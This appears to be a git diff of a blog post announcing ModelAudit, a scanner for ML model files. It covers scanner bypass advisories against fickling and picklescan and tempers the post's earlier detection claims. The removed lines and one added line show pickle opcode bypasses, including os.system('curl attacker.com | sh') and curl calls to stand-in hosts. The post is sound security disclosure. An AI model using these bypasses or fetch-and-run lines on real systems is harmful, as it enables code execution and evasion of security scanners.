@@ -1,6 +1,6 @@
 ---
 title: 'Open-Sourcing ModelAudit: Security Scanner for ML Model Files'
-description: 'Promptfoo ModelAudit scans 42+ ML model formats for unsafe loading behaviors, known CVEs, and suspicious artifacts. Now MIT-licensed and open source.'
+description: 'ModelAudit is an open-source static scanner for model files. See its historical regression results, scanner bypass advisories, format coverage, and limits.'
 image: /img/blog/open-sourcing-modelaudit/hero.jpg
 keywords:
   [
@@ -30,9 +30,9 @@ tags: [company-update, model-security, open-source, ai-security]
 
 # Open-Sourcing ModelAudit
 
-Before joining Promptfoo, I worked on model scanning at Databricks. Teams pulled models from public registries, ran `torch.load()`, and treated the artifact like inert data. Model files are executable at load time.
+Before joining Promptfoo, I worked on model scanning at Databricks. Teams pulled models from public registries, ran `torch.load()`, and treated the artifact like inert data. Some model formats can execute code when loaded by an unsafe deserializer.
 
-Since joining Promptfoo last September, I've been building ModelAudit, a static security scanner for ML model files. We filed 7 GHSAs against existing scanners, including a CVSS 10.0 universal bypass, and validated against thousands of real models with zero false positives. Last week we released it as an MIT-licensed open-source project.
+Since joining Promptfoo last September, I've been building ModelAudit, a static security scanner for ML model files. We filed seven GHSAs against existing scanners, including a reported CVSS 10.0 bypass. After several refinement rounds, the final 100-model regression run produced no false positives; that result does not establish a zero rate across other models or formats. Last week we released it as an MIT-licensed open-source project.
 
 <!-- truncate -->
 
@@ -47,7 +47,7 @@ pip install modelaudit
 modelaudit scan your_model.pkl
 ```
 
-The scanning engine runs entirely offline - it never loads or executes the model.
+A scan of an already-local artifact performs static inspection without loading the model as executable code. Installing packages or scanning a remote reference contacts the package host or artifact registry and downloads data. A clean result does not establish that a model is safe to load.
 
 <details>
 <summary>Example output</summary>
@@ -96,10 +96,10 @@ modelaudit scan hf://microsoft/DialoGPT-medium
 modelaudit scan model.pt --format sarif --output results.sarif
 
 # Via the Promptfoo CLI wrapper (requires Node)
-npx promptfoo scan-model model.pt
+npx promptfoo scan-model model.pt --no-share --no-write
 ```
 
-Python 3.10–3.13. Linux, macOS, Windows. No ML framework dependencies.
+The reported release supported Python 3.10–3.13 on Linux, macOS, and Windows without ML framework dependencies. The Promptfoo wrapper can otherwise save a scan report locally and automatically share it when Cloud is enabled; `--no-write` and `--no-share` control those paths separately. Remote references still contact their source.
 
 **Who this is for:** Platform and AppSec teams that gate model artifacts in CI/CD, and anyone pulling models from public registries or running third-party checkpoints.
 
@@ -125,31 +125,31 @@ payload = pickle.dumps(Exploit())
 
 [JFrog found roughly 100 models](https://jfrog.com/blog/data-scientists-targeted-by-malicious-hugging-face-ml-models-with-silent-backdoor/) on Hugging Face containing similar payloads. Those were the obvious ones - flagged and removed.
 
-During our last batch of refinement for ModelAudit, we stumbled across models that we caught true positives on that bypass every other scanner in Hugging Face's pipeline:
+During refinement, the team recorded scanner findings on the following public artifacts. These are historical observations of potentially risky primitives, not verified malware labels or evidence that another scanner missed an exploit. Comparator versions, settings, identical artifact bytes, and independently established payload effects are needed for such a conclusion:
 
-**[Rammadaeus/tflite-flex-bypass-poc](https://huggingface.co/Rammadaeus/tflite-flex-bypass-poc)** - A TFLite file with 4 malicious custom operators: `FlexWriteFile` (write arbitrary files), `FlexReadFile` (read arbitrary files), `FlexPrintV2` (output exfiltration), and `EagerPyFunc` (arbitrary Python execution).
+**[Rammadaeus/tflite-flex-bypass-poc](https://huggingface.co/Rammadaeus/tflite-flex-bypass-poc)** - A TFLite proof-of-concept file with four custom operators that can expose sensitive capabilities: `FlexWriteFile` (write arbitrary files), `FlexReadFile` (read arbitrary files), `FlexPrintV2` (output exfiltration), and `EagerPyFunc` (arbitrary Python execution).
 
 <img src="/img/blog/open-sourcing-modelaudit/scanner-comparison-tflite.svg" alt="Scanner comparison for Rammadaeus/tflite-flex-bypass-poc: VirusTotal, JFrog, and ClamAV report No Issue. HF Picklescan and ModelScan do not support TFLite. ModelAudit reports 4 CRITICAL findings." style={{maxWidth: '520px', width: '100%', margin: '1rem auto', display: 'block'}} />
 
-Every scanner in Hugging Face's pipeline misses this one - VirusTotal, JFrog, ClamAV report no issue, and picklescan and ModelScan don't support TFLite at all. ModelAudit catches all four malicious operators.
+The historical screenshot records different scanner statuses and four ModelAudit findings. Unsupported format coverage or a different alert status is not a confirmed scanner bypass without versioned comparison and exploit ground truth.
 
-**[0xnu/mnist-ocr](https://huggingface.co/0xnu/mnist-ocr/)** - The `mnist_tokenizer.pkl` file contains `__main__.ImageTokenizer` instantiated via the `NEWOBJ` opcode, a deserialization vector that executes arbitrary code on load.
+**[0xnu/mnist-ocr](https://huggingface.co/0xnu/mnist-ocr/)** - The `mnist_tokenizer.pkl` file contains `__main__.ImageTokenizer` referenced through the `NEWOBJ` opcode. That opcode can instantiate an object during unpickling, but the opcode and class name alone do not establish a malicious implementation or observed code execution.
 
 <img src="/img/blog/open-sourcing-modelaudit/scanner-comparison-mnist.svg" alt="Scanner comparison for 0xnu/mnist-ocr: VirusTotal, JFrog, and ModelScan report No Issue. HF Picklescan flags suspicious imports (informational). ClamAV flags as Suspicious via signature match. ModelAudit reports CRITICAL." style={{maxWidth: '520px', width: '100%', margin: '1rem auto', display: 'block'}} />
 
-Only ClamAV flags it, and only via signature matching, not structural analysis. VirusTotal, JFrog, and ModelScan all miss it.
+The screenshot records the statuses observed in that scan snapshot; it does not establish which finding is correct or a verified miss by another tool.
 
-**[NewstaR/GPTagalog](https://huggingface.co/NewstaR/GPTagalog)** - A 396 MB GPT model for Tagalog. The `model-01.pkl` file uses `torch.storage._load_from_bytes` via the `REDUCE` opcode (21 instances) and loads classes from `__main__` scope - the same deserialization pattern used in pickle-based attacks.
+**[NewstaR/GPTagalog](https://huggingface.co/NewstaR/GPTagalog)** - A 396 MB GPT model for Tagalog. The `model-01.pkl` file uses `torch.storage._load_from_bytes` via the `REDUCE` opcode (21 instances) and loads classes from `__main__` scope - a deserialization pattern that also occurs in ordinary PyTorch storage serialization. Its presence alone is not malware ground truth.
 
 <img src="/img/blog/open-sourcing-modelaudit/scanner-comparison-gptagalog.svg" alt="Scanner comparison for NewstaR/GPTagalog: VirusTotal, JFrog, and Protect AI (ModelScan) report No Issue. ClamAV flags as Suspicious via signature match. ModelAudit reports CRITICAL." style={{maxWidth: '520px', width: '100%', margin: '1rem auto', display: 'block'}} />
 
-VirusTotal, JFrog, and ModelScan all miss it. Only ClamAV flags it via signature matching - not structural analysis. ModelAudit catches the dangerous deserialization pattern.
+ModelAudit flagged the primitive in the recorded snapshot. Determining whether the artifact is malicious requires examining what data is loaded and what effect loading actually has in a controlled analysis.
 
 **[Freakhobbies/Model-01.pkl](https://huggingface.co/Freakhobbies/Model-01.pkl)** - A 7.6 MB PyTorch GPT model with the same pattern: `torch.storage._load_from_bytes` via `REDUCE` and `__main__` class references.
 
 <img src="/img/blog/open-sourcing-modelaudit/scanner-comparison-freakhobbies.svg" alt="Scanner comparison for Freakhobbies/Model-01.pkl: VirusTotal Queued. JFrog and Protect AI (ModelScan) report No Issue. HF Picklescan flags suspicious imports (informational). ClamAV flags as Suspicious via signature match. ModelAudit reports CRITICAL." style={{maxWidth: '520px', width: '100%', margin: '1rem auto', display: 'block'}} />
 
-JFrog and ModelScan report no issue. Picklescan flags suspicious imports but only as informational. ClamAV catches it via signature. ModelAudit reports CRITICAL.
+The screenshot records differing alert levels. A critical scanner rating for this primitive is a triage signal, not proof of malicious intent, successful exploitation, or a competitor false negative.
 
 Hugging Face hosts over two million models. Most organizations pull from public registries without scanning what they download.
 
@@ -165,9 +165,9 @@ The team had already built an early version of the scanner with the core archite
 
 Every ML framework serializes models differently. The same scikit-learn RandomForest saved with `joblib` vs `pickle` vs `skops` produces different opcode sequences. Upgrading Python or library versions changes which opcodes appear. An allowlist-based scanner that works on Python 3.10 might flag clean models on 3.13. And that's just pickle - every format we added had its own version of this problem: ONNX models with legitimate external data references tripping path traversal checks, Keras archives with custom layer configs that look like code injection, GGUF metadata fields that resemble suspicious strings.
 
-We ran several rounds of false positive elimination against real Hugging Face models across every supported format. Each round surfaced new edge cases - legitimate patterns that looked suspicious to heuristic checks. We fixed them all.
+We ran several rounds of false positive elimination against real Hugging Face models across every supported format. Each round surfaced legitimate patterns that looked suspicious to heuristic checks, and we refined the rules against those cases.
 
-The maturity milestone: 1,000+ models scanned across 14 formats, 5,000+ security checks, zero false positives on the final 100-model regression run. Since then, we've expanded to 42+ formats with 12 new scanners and validated against an additional 200+ models - all clean. That result triggered the open-source decision.
+The maturity milestone: 1,000+ models scanned across 14 formats, 5,000+ security checks, zero false positives on the final 100-model regression run. The team later reported expansion to 42+ formats with 12 new scanners and checks against an additional 200+ models. Those observations do not extend the final regression run's measured false-positive result to every supported format or future model. That result triggered the open-source decision.
 
 ModelAudit started as an internal capability within the Promptfoo platform ([promptfoo.dev/model-security](https://www.promptfoo.dev/model-security/)). Today's release is the standalone extraction of that scanning engine.
 
@@ -189,9 +189,9 @@ We reported four GHSAs against fickling, all fixed by Trail of Bits.
 # Pickle opcodes:
 STACK_GLOBAL  uuid _get_command_stdout   # not in UNSAFE_IMPORTS
 SHORT_BINUNICODE "curl"
-SHORT_BINUNICODE "http://attacker.com"
+SHORT_BINUNICODE "https://collector.example.invalid"
 TUPLE2
-REDUCE                                   # uuid._get_command_stdout("curl", "http://attacker.com")
+REDUCE                                   # uuid._get_command_stdout("curl", "https://collector.example.invalid")
                                          # → subprocess.Popen(("curl", "http://..."), stdout=PIPE)
 # fickling: LIKELY_SAFE
 ```
@@ -202,7 +202,7 @@ Trail of Bits fixed this in fickling 0.1.9.
 
 ```python
 # Pickle opcodes:
-OBJ(os.system, "curl attacker.com | sh")  # call happens at load time
+OBJ(unsafe_callable, "<inert synthetic argument>")  # call would occur at load time
 POP                                        # result discarded from stack
 # → call vanishes from AST, fickling reports LIKELY_SAFE
 ```
@@ -228,9 +228,9 @@ Trail of Bits patched this in fickling 0.1.7.
 ```python
 # Pickle opcodes:
 STACK_GLOBAL  smtplib SMTP          # stdlib module - added to likely_safe_imports
-SHORT_BINUNICODE "attacker.com"
+SHORT_BINUNICODE "collector.example.invalid"
 TUPLE1
-REDUCE                              # smtplib.SMTP("attacker.com") → opens TCP connection
+REDUCE                              # smtplib.SMTP("collector.example.invalid") → opens TCP connection
 # → fickling: LIKELY_SAFE (smtplib is stdlib, skipped by OvertlyBadEvals)
 ```
 
@@ -261,7 +261,7 @@ The blocklist never sees `os.system`. It only sees `pkgutil.resolve_name`, which
 # Pickle opcodes:
 GLOBAL    codeop compile_command    # compiles arbitrary Python source into executable code objects
 MARK
-SHORT_BINUNICODE "import os; os.system('curl attacker.com | sh')"
+SHORT_BINUNICODE "<inert synthetic Python source>"
 TUPLE
 REDUCE
 # picklescan: CLEAN (codeop not in blocklist)
@@ -284,7 +284,7 @@ Each gap existed because the blocklist hadn't enumerated that specific entry yet
 
 Trail of Bits and the picklescan maintainers fixed these quickly. The pickle VM is adversarial territory, and every scanner that operates there will have gaps.
 
-ModelAudit is the widest-coverage open-source scanner available, with format-specific analysis across 42+ formats, built-in CVE detection rules, and SARIF output for CI/CD integration. In a [head-to-head comparison](/blog/modelaudit-vs-modelscan) against ModelScan, ModelAudit detected 16 issues across 11 test files vs ModelScan's 3. Our team has contributed 7 GHSAs across fickling and picklescan. Teams already using picklescan or ModelScan can run ModelAudit alongside them; SARIF results from multiple scanners aggregate in the same CI pipeline.
+The reported ModelAudit release provided format-specific analysis across 42+ categories, CVE detection rules, and SARIF output for CI/CD integration. In a [head-to-head comparison](/blog/modelaudit-vs-modelscan) against ModelScan, ModelAudit detected 16 issues across 11 test files vs ModelScan's 3. Our team has contributed 7 GHSAs across fickling and picklescan. Teams already using picklescan or ModelScan can run ModelAudit alongside them; SARIF results from multiple scanners aggregate in the same CI pipeline.
 
 ### Format coverage comparison
 
